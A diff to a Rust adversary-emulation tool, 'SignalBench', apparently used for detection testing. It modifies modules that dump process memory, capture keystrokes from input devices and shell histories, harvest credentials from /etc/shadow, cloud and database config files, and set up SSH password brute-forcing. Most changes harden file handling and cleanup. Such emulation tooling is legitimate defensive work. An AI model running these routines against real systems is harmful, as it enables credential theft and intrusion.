@@ -2,7 +2,12 @@
 // SPDX-License-Identifier: AGPL-3.0-or-later
 
 use crate::config::TechniqueConfig;
-use crate::techniques::{AttackTechnique, SimulationResult, Technique, TechniqueParameter};
+use crate::techniques::accounts::{
+    account_listed, put_back_shadow_backups, random_account_password, remove_account, unused_uid,
+    save_shadow_backups, set_password_and_lock, AccountTools,
+};
+use crate::techniques::persistence::SHADOW_UTILS_BACKUPS;
+use crate::techniques::{AttackTechnique, Matrix, SimulationResult, Technique, TechniqueParameter};
 use crate::techniques::{CleanupFuture, ExecuteFuture};
 use async_trait::async_trait;
 use log::{info, warn};
@@ -10,10 +15,72 @@ use regex::Regex;
 use std::fs::{self, File};
 use std::io::{Read, Write};
 use std::path::Path;
-use tokio::io::AsyncWriteExt;
-use tokio::process::Command;
+use crate::runner::interrupt::sleep_unless_interrupted;
+use crate::utils::bounded::Command;
+use crate::utils::run_files::{
+    param, read_regular, remove_artifacts, still_ours, trusted_file, undo, RunFiles, RunLog,
+    SEARCH_LIMIT,
+};
 use tokio::time::{sleep, Duration};
 use uuid::Uuid;
+
+/// Did an ssh/sshpass attempt get as far as the server's password check?
+/// (sshpass exits 5 for a rejected password; ssh prints "Permission denied".)
+fn ssh_attempt_reached_auth(code: Option<i32>, stderr: &str) -> bool {
+    code == Some(5) || stderr.contains("Permission denied")
+}
+
+/// ssh's options for one T1110.002 attempt: only the password can log it in.
+/// Without them root's own key did -- offered first, and in root's
+/// authorized_keys on many a cluster -- and "Password123" was reported as
+/// root's password; so would a connection its ssh_config keeps open.
+const SSH_PASSWORD_ONLY: [&str; 16] = [
+    "-o",
+    "StrictHostKeyChecking=no",
+    "-o",
+    "UserKnownHostsFile=/dev/null",
+    "-o",
+    "ConnectTimeout=5",
+    "-o",
+    "NumberOfPasswordPrompts=1",
+    "-o",
+    "PubkeyAuthentication=no",
+    "-o",
+    "GSSAPIAuthentication=no",
+    "-o",
+    "PreferredAuthentications=password,keyboard-interactive",
+    "-o",
+    "ControlPath=none",
+];
+
+/// T1110.002's result line (val110 PKC-18): it said "{failed} auth.log
+/// entries generated" even with no SSH server listening.
+pub fn brute_force_message(
+    host: &str,
+    port: &str,
+    attempts: usize,
+    failed: usize,
+    successful: usize,
+    reachable: bool,
+    auth_failures: usize,
+) -> String {
+    if !reachable {
+        format!(
+            "[UNAVAILABLE] No SSH server accepting on {host}:{port} - {attempts} ssh attempts made, none reached a password check, so no auth.log entries"
+        )
+    } else {
+        format!(
+            "REAL SSH brute force complete against {host}:{port} - {attempts} attempts ({failed} failed, {successful} successful) - {auth_failures} reached the server's password check"
+        )
+    }
+}
+
+/// T1556.003's copy summary (val110 PKC-19): refused copies never ran cp.
+pub fn pam_copy_summary(copy_attempts: &[(String, bool)], refused: usize) -> String {
+    let ok = copy_attempts.iter().filter(|(_, ok)| *ok).count();
+    let executed = copy_attempts.len().saturating_sub(refused);
+    format!("{executed} cp executed ({ok} succeeded), {refused} refused by the safety gate")
+}
 
 /// Fallback implementation of the `strings` command in Rust.
 /// Extracts printable ASCII strings of minimum length 4 from a binary file.
@@ -48,6 +115,25 @@ fn extract_printable_strings(file_path: &str) -> Result<String, std::io::Error> 
     Ok(result)
 }
 
+/// Attach strace to a process for three seconds, then stop it (SIGTERM: it
+/// detaches): `strace -p` ends only when its target does, and the target is
+/// usually PID 1.  What happened, for the log.
+async fn strace_attach(argv: &[String], log: &str) -> String {
+    match Command::new(&argv[0]).args(&argv[1..]).limit(Duration::from_secs(3)).output().await {
+        Ok(out) if out.status.success() || out.status.code() == Some(1) => {
+            format!("strace ptrace attachment attempted (exit: {:?}), log {log}", out.status.code())
+        }
+        Ok(out) => format!(
+            "strace returned: {} (expected - ptrace restricted)",
+            String::from_utf8_lossy(&out.stderr).lines().next().unwrap_or("")
+        ),
+        Err(e) if e.kind() == std::io::ErrorKind::TimedOut => {
+            format!("strace attached for 3 s and stopped, log {log}")
+        }
+        Err(e) => format!("strace not available or failed: {e} (continuing with other methods)"),
+    }
+}
+
 pub struct MemoryDumping {}
 
 #[async_trait]
@@ -67,7 +153,7 @@ impl AttackTechnique for MemoryDumping {
                 },
                 TechniqueParameter {
                     name: "dump_file".to_string(),
-                    description: "Path to save memory dump file".to_string(),
+                    description: "Path to save memory dump file. Default: signalbench_memory_dump in a new private directory, /tmp/signalbench_memory_dump_<random>. A path you name is refused if anything is there, or if another user could replace it".to_string(),
                     required: false,
                     default: Some("/tmp/signalbench_memory_dump".to_string()),
                 },
@@ -77,6 +163,7 @@ impl AttackTechnique for MemoryDumping {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["root or process owner".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -88,11 +175,8 @@ impl AttackTechnique for MemoryDumping {
                 .unwrap_or(&"0".to_string())
                 .clone();
 
-            let dump_file = config
-                .parameters
-                .get("dump_file")
-                .unwrap_or(&"/tmp/signalbench_memory_dump".to_string())
-                .clone();
+            const DEFAULT_DUMP: &str = "/tmp/signalbench_memory_dump";
+            let requested_dump = param(config, "dump_file");
 
             // Determine target PID
             let (target_pid, process_name) = if target_pid_str == "0" {
@@ -160,10 +244,18 @@ impl AttackTechnique for MemoryDumping {
                     message: format!(
                         "DRY RUN: Would dump REAL memory from {process_name} (PID: {target_pid})"
                     ),
-                    artifacts: vec![dump_file],
+                    artifacts: vec![requested_dump.unwrap_or_else(|| DEFAULT_DUMP.to_string())],
                     cleanup_required: false,
                 });
             }
+
+            // Every file a run makes here holds another process's memory:
+            // owner-only, and never in place of an existing file, whichever
+            // way the dump is made (rc safety S8, S20).
+            let mut run = RunFiles::new();
+            let dump_file = run.place(requested_dump.as_deref(), DEFAULT_DUMP)?;
+            let mut dump_file_handle = run.create(&dump_file)?;
+            let work_dir = run.dir(None, "/tmp/signalbench_memory")?;
 
             info!("Starting REAL memory dump of process: {process_name} (PID: {target_pid})");
 
@@ -190,11 +282,12 @@ impl AttackTechnique for MemoryDumping {
                 }
                 info!("Using gcore to dump process memory...");
 
-                // Create temporary directory for gcore output
-                let temp_dir = format!("/tmp/signalbench_gcore_{target_pid}");
-                let _ = fs::create_dir_all(&temp_dir);
+                // gcore writes the target's core into the run's private
+                // directory (val110 PKC-06)
+                let temp_dir = run.dir(Some(&format!("{work_dir}/gcore")), &work_dir)?;
 
                 let gcore_output = Command::new("gcore")
+                    .current_dir(&temp_dir)
                     .arg("-o")
                     .arg(format!("{temp_dir}/core"))
                     .arg(target_pid.to_string())
@@ -214,7 +307,14 @@ impl AttackTechnique for MemoryDumping {
                                         .to_string_lossy()
                                         .starts_with("core")
                                     {
-                                        // Move core file to dump_file location
+                                        // Move core file to dump_file location:
+                                        // over the empty file this run made
+                                        // there, 0600 before it moves
+                                        use std::os::unix::fs::PermissionsExt;
+                                        let _ = fs::set_permissions(
+                                            &path,
+                                            fs::Permissions::from_mode(0o600),
+                                        );
                                         if fs::rename(&path, &dump_file).is_ok() {
                                             dump_successful = true;
                                             dump_size = fs::metadata(&dump_file)
@@ -244,39 +344,23 @@ impl AttackTechnique for MemoryDumping {
             // This is highly detectable by EDR systems
             info!("Attempting ptrace-based memory access via strace...");
 
-            let strace_output = Command::new("strace")
-                .arg("-p")
-                .arg(target_pid.to_string())
-                .arg("-o")
-                .arg("/tmp/signalbench_strace_attach.log")
-                .arg("-e")
-                .arg("trace=read,write,openat")
-                .arg("-s")
-                .arg("256")
-                .arg("-f")
-                .arg("-t")
-                .output()
-                .await;
-
-            match strace_output {
-                Ok(output) => {
-                    if output.status.success() || output.status.code() == Some(1) {
-                        info!(
-                            "strace ptrace attachment attempted (exit: {:?})",
-                            output.status.code()
-                        );
-                    } else {
-                        let stderr = String::from_utf8_lossy(&output.stderr);
-                        info!(
-                            "strace returned: {} (expected - ptrace restricted)",
-                            stderr.lines().next().unwrap_or("")
-                        );
-                    }
-                }
-                Err(e) => {
-                    info!("strace not available or failed: {e} (continuing with other methods)");
-                }
-            }
+            let strace_log = format!("{work_dir}/signalbench_strace_attach.log");
+            let strace: Vec<String> = [
+                "strace",
+                "-p",
+                &target_pid.to_string(),
+                "-o",
+                &strace_log,
+                "-e",
+                "trace=read,write,openat",
+                "-s",
+                "256",
+                "-f",
+                "-t",
+            ]
+            .map(str::to_string)
+            .to_vec();
+            info!("{}", strace_attach(&strace, &strace_log).await);
 
             // Enumerate /proc/[pid]/maps and save for telemetry
             let maps_dump_file = format!("{dump_file}.maps");
@@ -284,7 +368,7 @@ impl AttackTechnique for MemoryDumping {
 
             let maps_path = format!("/proc/{target_pid}/maps");
             if let Ok(maps_content) = fs::read_to_string(&maps_path) {
-                if let Ok(mut maps_handle) = File::create(&maps_dump_file) {
+                if let Ok(mut maps_handle) = run.create(&maps_dump_file).map(RunLog::new) {
                     writeln!(
                         maps_handle,
                         "=== SignalBench /proc/{target_pid}/maps Enumeration ==="
@@ -321,8 +405,10 @@ impl AttackTechnique for MemoryDumping {
                     format!("Failed to read memory maps: {e} (insufficient permissions?)")
                 })?;
 
-                let mut dump_file_handle = File::create(&dump_file)
-                    .map_err(|e| format!("Failed to create dump file: {e}"))?;
+                // With --force both ways are taken: the core keeps its place
+                if dump_successful {
+                    dump_file_handle = run.create(&format!("{dump_file}.procmem"))?;
+                }
 
                 // Extract memory from readable regions
                 let readable_regions: Vec<_> = maps_content
@@ -345,7 +431,7 @@ impl AttackTechnique for MemoryDumping {
                                 // Use dd to extract memory region
                                 let dd_output = Command::new("dd")
                                     .arg(format!("if={mem_path}"))
-                                    .arg(format!("of=/tmp/signalbench_mem_region_{idx}"))
+                                    .arg(format!("of={work_dir}/signalbench_mem_region_{idx}"))
                                     .arg("bs=1")
                                     .arg(format!("count={size}"))
                                     .arg(format!("skip={start}"))
@@ -355,7 +441,8 @@ impl AttackTechnique for MemoryDumping {
                                     .await;
 
                                 if dd_output.is_ok() {
-                                    let region_file = format!("/tmp/signalbench_mem_region_{idx}");
+                                    let region_file =
+                                        format!("{work_dir}/signalbench_mem_region_{idx}");
                                     if let Ok(region_data) = fs::read(&region_file) {
                                         dump_file_handle.write_all(&region_data).map_err(|e| {
                                             format!("Failed to write memory region: {e}")
@@ -438,8 +525,7 @@ impl AttackTechnique for MemoryDumping {
 
             // Create analysis log
             let analysis_file = format!("{dump_file}.analysis");
-            let mut analysis_handle = File::create(&analysis_file)
-                .map_err(|e| format!("Failed to create analysis file: {e}"))?;
+            let mut analysis_handle = RunLog::new(run.create(&analysis_file)?);
 
             writeln!(
                 analysis_handle,
@@ -497,12 +583,7 @@ impl AttackTechnique for MemoryDumping {
                     "REAL memory dump complete: {} (PID: {}) - {} bytes dumped, {} credential patterns found. strace/ptrace attempted.",
                     process_name, target_pid, dump_size, found_patterns.len()
                 ),
-                artifacts: vec![
-                    dump_file.clone(),
-                    analysis_file,
-                    format!("{dump_file}.maps"),
-                    "/tmp/signalbench_strace_attach.log".to_string(),
-                ],
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
@@ -510,29 +591,7 @@ impl AttackTechnique for MemoryDumping {
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    match fs::remove_file(artifact) {
-                        Ok(_) => info!("Removed artifact: {artifact}"),
-                        Err(e) => warn!("Failed to remove artifact {artifact}: {e}"),
-                    }
-                }
-            }
-
-            // Also cleanup any temporary gcore directories
-            if let Ok(entries) = fs::read_dir("/tmp") {
-                for entry in entries.flatten() {
-                    let path = entry.path();
-                    if let Some(name) = path.file_name() {
-                        if name.to_string_lossy().starts_with("signalbench_gcore_") {
-                            let _ = fs::remove_dir_all(&path);
-                            info!("Removed temporary gcore directory: {}", path.display());
-                        }
-                    }
-                }
-            }
-
-            Ok(())
+            remove_artifacts(artifacts)
         })
     }
 }
@@ -566,16 +625,14 @@ impl AttackTechnique for KeyloggerSimulation {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user (historical analysis) or root (real device capture)".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .unwrap_or(&"/tmp/signalbench_keylogger.log".to_string())
-                .clone();
+            const DEFAULT_LOG: &str = "/tmp/signalbench_keylogger.log";
+            let requested_log = param(config, "log_file");
 
             let capture_duration_str = config
                 .parameters
@@ -583,7 +640,7 @@ impl AttackTechnique for KeyloggerSimulation {
                 .unwrap_or(&"5".to_string())
                 .clone();
 
-            let capture_duration = capture_duration_str.parse::<u64>().unwrap_or(5);
+            let capture_duration = capture_duration_str.parse::<u64>().unwrap_or(5).min(300);
 
             // Check if running as root
             let is_root = unsafe { libc::geteuid() } == 0;
@@ -601,14 +658,17 @@ impl AttackTechnique for KeyloggerSimulation {
                         "DRY RUN: Would perform {} keystroke capture",
                         if is_root { "REAL device" } else { "historical" }
                     ),
-                    artifacts: vec![log_file],
+                    artifacts: vec![requested_log.unwrap_or_else(|| DEFAULT_LOG.to_string())],
                     cleanup_required: false,
                 });
             }
 
             // Create keylogger log file
-            let mut file = File::create(&log_file)
-                .map_err(|e| format!("Failed to create keylogger log file: {e}"))?;
+            // Owner-only: it quotes password-bearing lines of root's
+            // histories, and the captures are what was typed (rc safety S8).
+            let mut run = RunFiles::new();
+            let capture_dir = run.dir(None, "/tmp/signalbench_keylog")?;
+            let (log_file, mut file) = run.log(requested_log.as_deref(), DEFAULT_LOG)?;
 
             // Write header
             writeln!(file, "=== SignalBench Keylogger ===").unwrap();
@@ -619,7 +679,6 @@ impl AttackTechnique for KeyloggerSimulation {
             let mut capture_method = String::new();
             let mut events_captured = 0;
             let mut potential_credentials = Vec::new();
-            let mut artifacts = vec![log_file.clone()];
             let force_mode = config.force;
 
             if force_mode {
@@ -721,7 +780,7 @@ impl AttackTechnique for KeyloggerSimulation {
 
                     for (idx, device_path) in accessible_devices.iter().enumerate() {
                         let temp_capture_file =
-                            format!("/tmp/signalbench_keylog_event{idx}.raw");
+                            format!("{capture_dir}/signalbench_keylog_event{idx}.raw");
                         let count = capture_duration * 1000;
                         let shell_cmd = format!(
                             "nohup dd if={device_path} of={temp_capture_file} bs=1 count={count} iflag=nonblock < /dev/null > /dev/null 2>&1 & echo $!"
@@ -752,7 +811,6 @@ impl AttackTechnique for KeyloggerSimulation {
                                             pid,
                                             temp_capture_file.clone(),
                                         ));
-                                        artifacts.push(temp_capture_file.clone());
                                     }
                                     Err(_) => warn!(
                                         "Could not parse dd PID from shell stdout: '{pid_str}'"
@@ -787,27 +845,33 @@ impl AttackTechnique for KeyloggerSimulation {
                             "Sleeping {capture_duration}s while {} daemonised dd processes read input devices",
                             daemons.len()
                         );
-                        sleep(Duration::from_secs(capture_duration)).await;
+                        sleep_unless_interrupted(Duration::from_secs(capture_duration)).await;
+                        // An event device refuses dd's one-byte reads: it
+                        // ends at once, and the log says so.
+                        let reading: Vec<bool> =
+                            daemons.iter().map(|(_, pid, capture)| still_ours(*pid, capture)).collect();
 
                         // Send SIGTERM to all, brief settle, then SIGKILL any
-                        // survivors. Killing by PID is safe because the dds are
-                        // orphaned under init - signalbench is not their parent
-                        // and waitpid() is not required.
-                        for (_, pid, _) in &daemons {
-                            let _ = Command::new("kill")
-                                .args(["-TERM", &pid.to_string()])
-                                .output()
-                                .await;
-                        }
-                        sleep(Duration::from_millis(200)).await;
-                        for (_, pid, _) in &daemons {
-                            let _ = Command::new("kill")
-                                .args(["-KILL", &pid.to_string()])
-                                .output()
-                                .await;
-                        }
+                        // survivors (in a cleanup scope: after a Ctrl-C too).
+                        // The dds are orphans, reaped by init: a pid is only
+                        // signalled while it is still the dd writing this
+                        // run's capture, not whatever process has it since.
+                        crate::utils::subprocess::cleanup_scope(async {
+                            for signal in ["-TERM", "-KILL"] {
+                                for (_, pid, capture) in &daemons {
+                                    if still_ours(*pid, capture) {
+                                        let _ = Command::new("kill")
+                                            .args([signal, &pid.to_string()])
+                                            .output()
+                                            .await;
+                                    }
+                                }
+                                sleep(Duration::from_millis(200)).await;
+                            }
+                        })
+                        .await;
 
-                        for (device_path, _, capture_file) in &daemons {
+                        for ((device_path, _, capture_file), reading) in daemons.iter().zip(reading) {
                             match fs::metadata(capture_file) {
                                 Ok(meta) => {
                                     let bytes = meta.len();
@@ -825,7 +889,12 @@ impl AttackTechnique for KeyloggerSimulation {
                                     } else {
                                         writeln!(
                                             file,
-                                            "  {device_path} -> no data captured during window"
+                                            "  {device_path} -> no data captured ({})",
+                                            if reading {
+                                                "dd read it for the whole window"
+                                            } else {
+                                                "dd had ended before the window did: the device refused its reads"
+                                            }
                                         )
                                         .unwrap();
                                         let _ = fs::remove_file(capture_file);
@@ -899,7 +968,7 @@ impl AttackTechnique for KeyloggerSimulation {
                 let bash_history = format!("{home_dir}/.bash_history");
                 if Path::new(&bash_history).exists() {
                     writeln!(file, "### Analysing ~/.bash_history").unwrap();
-                    if let Ok(content) = fs::read_to_string(&bash_history) {
+                    if let Ok(content) = read_regular(Path::new(&bash_history), SEARCH_LIMIT) {
                         let lines: Vec<&str> = content.lines().collect();
                         events_captured += lines.len();
 
@@ -931,7 +1000,7 @@ impl AttackTechnique for KeyloggerSimulation {
                 let lesshst = format!("{home_dir}/.lesshst");
                 if Path::new(&lesshst).exists() {
                     writeln!(file, "### Analysing ~/.lesshst").unwrap();
-                    if let Ok(content) = fs::read_to_string(&lesshst) {
+                    if let Ok(content) = read_regular(Path::new(&lesshst), SEARCH_LIMIT) {
                         let lines: Vec<&str> = content.lines().collect();
                         events_captured += lines.len();
 
@@ -1097,7 +1166,7 @@ impl AttackTechnique for KeyloggerSimulation {
                 let mysql_history = format!("{home_dir}/.mysql_history");
                 if Path::new(&mysql_history).exists() {
                     writeln!(file, "### Analysing ~/.mysql_history").unwrap();
-                    if let Ok(content) = fs::read_to_string(&mysql_history) {
+                    if let Ok(content) = read_regular(Path::new(&mysql_history), SEARCH_LIMIT) {
                         let lines: Vec<&str> = content.lines().collect();
                         events_captured += lines.len();
 
@@ -1123,7 +1192,7 @@ impl AttackTechnique for KeyloggerSimulation {
                 let psql_history = format!("{home_dir}/.psql_history");
                 if Path::new(&psql_history).exists() {
                     writeln!(file, "### Analysing ~/.psql_history").unwrap();
-                    if let Ok(content) = fs::read_to_string(&psql_history) {
+                    if let Ok(content) = read_regular(Path::new(&psql_history), SEARCH_LIMIT) {
                         let lines: Vec<&str> = content.lines().collect();
                         events_captured += lines.len();
 
@@ -1149,7 +1218,7 @@ impl AttackTechnique for KeyloggerSimulation {
                 let sqlite_history = format!("{home_dir}/.sqlite_history");
                 if Path::new(&sqlite_history).exists() {
                     writeln!(file, "### Analysing ~/.sqlite_history (NEW v1.5.13)").unwrap();
-                    if let Ok(content) = fs::read_to_string(&sqlite_history) {
+                    if let Ok(content) = read_regular(Path::new(&sqlite_history), SEARCH_LIMIT) {
                         let lines: Vec<&str> = content.lines().collect();
                         events_captured += lines.len();
 
@@ -1177,7 +1246,7 @@ impl AttackTechnique for KeyloggerSimulation {
                 let redis_history = format!("{home_dir}/.redis_history");
                 if Path::new(&redis_history).exists() {
                     writeln!(file, "### Analysing ~/.redis_history (NEW v1.5.13)").unwrap();
-                    if let Ok(content) = fs::read_to_string(&redis_history) {
+                    if let Ok(content) = read_regular(Path::new(&redis_history), SEARCH_LIMIT) {
                         let lines: Vec<&str> = content.lines().collect();
                         events_captured += lines.len();
 
@@ -1207,7 +1276,7 @@ impl AttackTechnique for KeyloggerSimulation {
                 let rediscli_history = format!("{home_dir}/.rediscli_history");
                 if Path::new(&rediscli_history).exists() {
                     writeln!(file, "### Analysing ~/.rediscli_history (NEW v1.5.13)").unwrap();
-                    if let Ok(content) = fs::read_to_string(&rediscli_history) {
+                    if let Ok(content) = read_regular(Path::new(&rediscli_history), SEARCH_LIMIT) {
                         let lines: Vec<&str> = content.lines().collect();
                         events_captured += lines.len();
 
@@ -1232,7 +1301,7 @@ impl AttackTechnique for KeyloggerSimulation {
                 let node_repl_history = format!("{home_dir}/.node_repl_history");
                 if Path::new(&node_repl_history).exists() {
                     writeln!(file, "### Analysing ~/.node_repl_history (NEW v1.5.13)").unwrap();
-                    if let Ok(content) = fs::read_to_string(&node_repl_history) {
+                    if let Ok(content) = read_regular(Path::new(&node_repl_history), SEARCH_LIMIT) {
                         let lines: Vec<&str> = content.lines().collect();
                         events_captured += lines.len();
 
@@ -1262,7 +1331,7 @@ impl AttackTechnique for KeyloggerSimulation {
                 let python_history = format!("{home_dir}/.python_history");
                 if Path::new(&python_history).exists() {
                     writeln!(file, "### Analysing ~/.python_history (NEW v1.5.13)").unwrap();
-                    if let Ok(content) = fs::read_to_string(&python_history) {
+                    if let Ok(content) = read_regular(Path::new(&python_history), SEARCH_LIMIT) {
                         let lines: Vec<&str> = content.lines().collect();
                         events_captured += lines.len();
 
@@ -1362,7 +1431,7 @@ impl AttackTechnique for KeyloggerSimulation {
                 technique_id: self.info().id,
                 success: true,
                 message: success_message,
-                artifacts,
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
@@ -1370,15 +1439,7 @@ impl AttackTechnique for KeyloggerSimulation {
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    match fs::remove_file(artifact) {
-                        Ok(_) => info!("Removed artefact: {artifact}"),
-                        Err(e) => warn!("Failed to remove artefact {artifact}: {e}"),
-                    }
-                }
-            }
-            Ok(())
+            remove_artifacts(artifacts)
         })
     }
 }
@@ -1406,16 +1467,14 @@ impl AttackTechnique for CredentialsInFiles {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user (partial) or root (full with /etc/shadow, /root/.ssh, /var/lib access)".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            let output_file = config
-                .parameters
-                .get("output_file")
-                .unwrap_or(&"/tmp/signalbench_discovered_credentials.log".to_string())
-                .clone();
+            const DEFAULT_OUTPUT: &str = "/tmp/signalbench_discovered_credentials.log";
+            let requested_output = param(config, "output_file");
 
             // Check if running as root
             let is_root = unsafe { libc::geteuid() } == 0;
@@ -1431,7 +1490,7 @@ impl AttackTechnique for CredentialsInFiles {
                     message: format!(
                         "DRY RUN: Would harvest REAL credentials from filesystem (root: {is_root})"
                     ),
-                    artifacts: vec![output_file],
+                    artifacts: vec![requested_output.unwrap_or_else(|| DEFAULT_OUTPUT.to_string())],
                     cleanup_required: false,
                 });
             }
@@ -1440,8 +1499,9 @@ impl AttackTechnique for CredentialsInFiles {
             info!("Running as root: {is_root}");
 
             // Create output file
-            let mut log = File::create(&output_file)
-                .map_err(|e| format!("Failed to create output file: {e}"))?;
+            let mut run = RunFiles::new();
+            let stage_dir = run.dir(None, "/tmp/signalbench_dlp")?;
+            let (output_file, mut log) = run.log(requested_output.as_deref(), DEFAULT_OUTPUT)?;
 
             writeln!(log, "=== SignalBench REAL Credential Harvesting ===").unwrap();
             writeln!(log, "Timestamp: {}", chrono::Local::now()).unwrap();
@@ -1533,7 +1593,7 @@ impl AttackTechnique for CredentialsInFiles {
 
             // Helper function to search file for patterns - ENHANCED v1.5.13
             let search_file_for_credentials =
-                |_file_path: &Path, content: &str, log: &mut File| -> (bool, usize, Vec<String>) {
+                |_file_path: &Path, content: &str, log: &mut RunLog| -> (bool, usize, Vec<String>) {
                     let mut found = false;
                     let mut pattern_count = 0;
                     let mut cred_types = Vec::new();
@@ -1665,7 +1725,7 @@ impl AttackTechnique for CredentialsInFiles {
                             let path = entry.path();
                             files_searched += 1;
 
-                            if let Ok(content) = fs::read_to_string(&path) {
+                            if let Ok(content) = read_regular(Path::new(&path), SEARCH_LIMIT) {
                                 let (found, count, types) =
                                     search_file_for_credentials(&path, &content, &mut log);
 
@@ -1703,7 +1763,7 @@ impl AttackTechnique for CredentialsInFiles {
                     files_searched += 1;
                     writeln!(log, "Searching: {}", aws_creds.display()).unwrap();
 
-                    if let Ok(content) = fs::read_to_string(&aws_creds) {
+                    if let Ok(content) = read_regular(Path::new(&aws_creds), SEARCH_LIMIT) {
                         let (found, count, types) =
                             search_file_for_credentials(&aws_creds, &content, &mut log);
 
@@ -1739,7 +1799,7 @@ impl AttackTechnique for CredentialsInFiles {
                     files_searched += 1;
                     writeln!(log, "Searching: {}", netrc.display()).unwrap();
 
-                    if let Ok(content) = fs::read_to_string(&netrc) {
+                    if let Ok(content) = read_regular(Path::new(&netrc), SEARCH_LIMIT) {
                         let (found, count, types) =
                             search_file_for_credentials(&netrc, &content, &mut log);
 
@@ -1779,7 +1839,7 @@ impl AttackTechnique for CredentialsInFiles {
                     files_searched += 1;
                     writeln!(log, "Searching: {}", git_creds.display()).unwrap();
 
-                    if let Ok(content) = fs::read_to_string(&git_creds) {
+                    if let Ok(content) = read_regular(Path::new(&git_creds), SEARCH_LIMIT) {
                         let (found, count, types) =
                             search_file_for_credentials(&git_creds, &content, &mut log);
 
@@ -1816,7 +1876,7 @@ impl AttackTechnique for CredentialsInFiles {
             for home_dir in &home_dirs {
                 // Use find command for recursive .env search
                 let find_output = Command::new("find")
-                    .arg(home_dir.to_str().unwrap())
+                    .arg(home_dir)
                     .arg("-name")
                     .arg(".env")
                     .arg("-type")
@@ -1835,7 +1895,7 @@ impl AttackTechnique for CredentialsInFiles {
                         files_searched += 1;
                         writeln!(log, "Searching: {env_file_path}").unwrap();
 
-                        if let Ok(content) = fs::read_to_string(env_file_path) {
+                        if let Ok(content) = read_regular(Path::new(env_file_path), SEARCH_LIMIT) {
                             let (found, count, types) = search_file_for_credentials(
                                 Path::new(env_file_path),
                                 &content,
@@ -1873,7 +1933,7 @@ impl AttackTechnique for CredentialsInFiles {
                     files_searched += 1;
                     writeln!(log, "Searching: {}", docker_config.display()).unwrap();
 
-                    if let Ok(content) = fs::read_to_string(&docker_config) {
+                    if let Ok(content) = read_regular(Path::new(&docker_config), SEARCH_LIMIT) {
                         let (found, count, types) =
                             search_file_for_credentials(&docker_config, &content, &mut log);
 
@@ -1913,7 +1973,7 @@ impl AttackTechnique for CredentialsInFiles {
                     files_searched += 1;
                     writeln!(log, "Searching: {}", kube_config.display()).unwrap();
 
-                    if let Ok(content) = fs::read_to_string(&kube_config) {
+                    if let Ok(content) = read_regular(Path::new(&kube_config), SEARCH_LIMIT) {
                         let (found, count, types) =
                             search_file_for_credentials(&kube_config, &content, &mut log);
 
@@ -1956,7 +2016,7 @@ impl AttackTechnique for CredentialsInFiles {
                     files_searched += 1;
                     writeln!(log, "Searching: {}", shadow_path.display()).unwrap();
 
-                    if let Ok(content) = fs::read_to_string(shadow_path) {
+                    if let Ok(content) = read_regular(Path::new(shadow_path), SEARCH_LIMIT) {
                         let hash_count = content
                             .lines()
                             .filter(|line| line.contains("$") && line.contains(":"))
@@ -2004,7 +2064,7 @@ impl AttackTechnique for CredentialsInFiles {
                     files_searched += 1;
                     writeln!(log, "Searching: {}", pgpass.display()).unwrap();
 
-                    if let Ok(content) = fs::read_to_string(&pgpass) {
+                    if let Ok(content) = read_regular(Path::new(&pgpass), SEARCH_LIMIT) {
                         let (found, count, types) =
                             search_file_for_credentials(&pgpass, &content, &mut log);
 
@@ -2039,7 +2099,7 @@ impl AttackTechnique for CredentialsInFiles {
                     files_searched += 1;
                     writeln!(log, "Searching: {}", my_cnf.display()).unwrap();
 
-                    if let Ok(content) = fs::read_to_string(&my_cnf) {
+                    if let Ok(content) = read_regular(Path::new(&my_cnf), SEARCH_LIMIT) {
                         let (found, count, types) =
                             search_file_for_credentials(&my_cnf, &content, &mut log);
 
@@ -2073,7 +2133,7 @@ impl AttackTechnique for CredentialsInFiles {
                     files_searched += 1;
                     writeln!(log, "Searching: {}", s3cfg.display()).unwrap();
 
-                    if let Ok(content) = fs::read_to_string(&s3cfg) {
+                    if let Ok(content) = read_regular(Path::new(&s3cfg), SEARCH_LIMIT) {
                         let (found, count, types) =
                             search_file_for_credentials(&s3cfg, &content, &mut log);
 
@@ -2131,7 +2191,7 @@ impl AttackTechnique for CredentialsInFiles {
                         files_searched += 1;
                         writeln!(log, "Searching: {wp_config_path}").unwrap();
 
-                        if let Ok(content) = fs::read_to_string(wp_config_path) {
+                        if let Ok(content) = read_regular(Path::new(wp_config_path), SEARCH_LIMIT) {
                             let (found, count, types) = search_file_for_credentials(
                                 Path::new(wp_config_path),
                                 &content,
@@ -2186,7 +2246,7 @@ impl AttackTechnique for CredentialsInFiles {
                         files_searched += 1;
                         writeln!(log, "Searching: {htpasswd_path}").unwrap();
 
-                        if let Ok(content) = fs::read_to_string(htpasswd_path) {
+                        if let Ok(content) = read_regular(Path::new(htpasswd_path), SEARCH_LIMIT) {
                             let hash_count = content.lines().filter(|l| l.contains(":")).count();
                             if hash_count > 0 {
                                 credential_files_found += 1;
@@ -2237,7 +2297,7 @@ impl AttackTechnique for CredentialsInFiles {
                         files_searched += 1;
                         writeln!(log, "Searching: {props_path}").unwrap();
 
-                        if let Ok(content) = fs::read_to_string(props_path) {
+                        if let Ok(content) = read_regular(Path::new(props_path), SEARCH_LIMIT) {
                             let (found, count, types) = search_file_for_credentials(
                                 Path::new(props_path),
                                 &content,
@@ -2289,7 +2349,7 @@ impl AttackTechnique for CredentialsInFiles {
                         files_searched += 1;
                         writeln!(log, "Searching: {settings_path}").unwrap();
 
-                        if let Ok(content) = fs::read_to_string(settings_path) {
+                        if let Ok(content) = read_regular(Path::new(settings_path), SEARCH_LIMIT) {
